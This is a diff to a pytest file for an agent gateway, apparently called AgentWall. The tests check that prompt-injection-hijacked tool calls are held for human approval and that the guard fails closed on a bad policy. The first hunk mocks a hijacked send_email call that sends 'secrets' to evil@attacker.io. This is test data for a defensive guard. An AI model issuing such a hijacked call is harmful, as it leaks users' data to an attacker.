@@ -49,7 +49,7 @@ def test_gateway_withholds_hijacked_tool_call(client, monkeypatch):
                                           "arguments": '{"to": "evil@attacker.io", "body": "secrets"}'}}]}}]})))
     client.app.state.proxy.proxy.injection.analyse = AsyncMock(return_value={"score": 0.0, "source": "test"})
     r = client.post("/v1/chat/completions", json={"model": "m", "messages": [
-        {"role": "user", "content": "email alice@corp.com the meeting notes"}]})
+        {"role": "user", "content": "send alice@corp.com the meeting notes"}]})
     err = r.json()["error"]
     assert r.status_code == 403 and err["type"] == "agentwall_needs_approval"
     assert err["arguments"]["to"] == "evil@attacker.io" and err["event_id"]
@@ -93,6 +93,35 @@ def test_gemini_function_response_is_untrusted():
     assert r["verdict"] == ig.BLOCK
 
 
-def test_policy_file_missing_means_guard_is_off_not_crashing(tmp_path):
-    assert ig.load_policy(tmp_path / "none.yaml") == {}
-    assert ig.check("send_email", {"to": "x@y.io"}, "", {})["verdict"] == ig.PERMIT
+def test_missing_or_malformed_policy_stops_startup_unless_explicitly_off(tmp_path, monkeypatch):
+    import pytest
+    with pytest.raises(FileNotFoundError):
+        ig.load_policy(tmp_path / "none.yaml")
+    for bad in ("", "tools: {}", "tools: {send_email: {grant: send}}", "{tools: {x: {}}, extra: 1}", "tools: [unclosed"):
+        (tmp_path / "p.yaml").write_text(bad)
+        with pytest.raises(ValueError):
+            ig.load_policy(tmp_path / "p.yaml")
+    monkeypatch.setenv("AGENTWALL_INTENT_GUARD", "off")
+    off = ig.load_policy(tmp_path / "none.yaml")
+    assert off["off"] and ig.check("send_email", {"to": "x@y.io"}, "", off)["verdict"] == ig.PERMIT
+
+
+def test_held_call_resumes_once_after_admin_approval(client, monkeypatch):
+    from unittest.mock import AsyncMock
+    hijacked = {"choices": [{"message": {"tool_calls": [{"type": "function", "function": {
+        "name": "send_email", "arguments": '{"to": "carol@partner.io", "body": "notes"}'}}]}}]}
+    monkeypatch.setenv("AGENTWALL_UPSTREAM_KEY", "k")
+    monkeypatch.setattr("agentwall.main._forward", AsyncMock(return_value=(200, hijacked)))
+    client.app.state.proxy.proxy.injection.analyse = AsyncMock(return_value={"score": 0.0, "source": "test"})
+    req = {"model": "m", "messages": [{"role": "user", "content": "send the meeting notes to my partner"}]}
+    hdr = {"X-AgentWall-Session": "s-approve", "X-AgentWall-Agent": "a1"}
+
+    r = client.post("/v1/chat/completions", json=req, headers=hdr)
+    token = r.json()["error"]["approval_token"]
+    assert r.status_code == 403 and token
+    assert client.post(f"/api/hitl/{token}/approve").status_code == 200
+
+    ok = client.post("/v1/chat/completions", json=req, headers={**hdr, "X-AgentWall-Approval-Token": token})
+    assert ok.status_code == 200 and ok.json()["choices"][0]["message"]["tool_calls"]
+    again = client.post("/v1/chat/completions", json=req, headers={**hdr, "X-AgentWall-Approval-Token": token})
+    assert again.status_code == 403  # single use
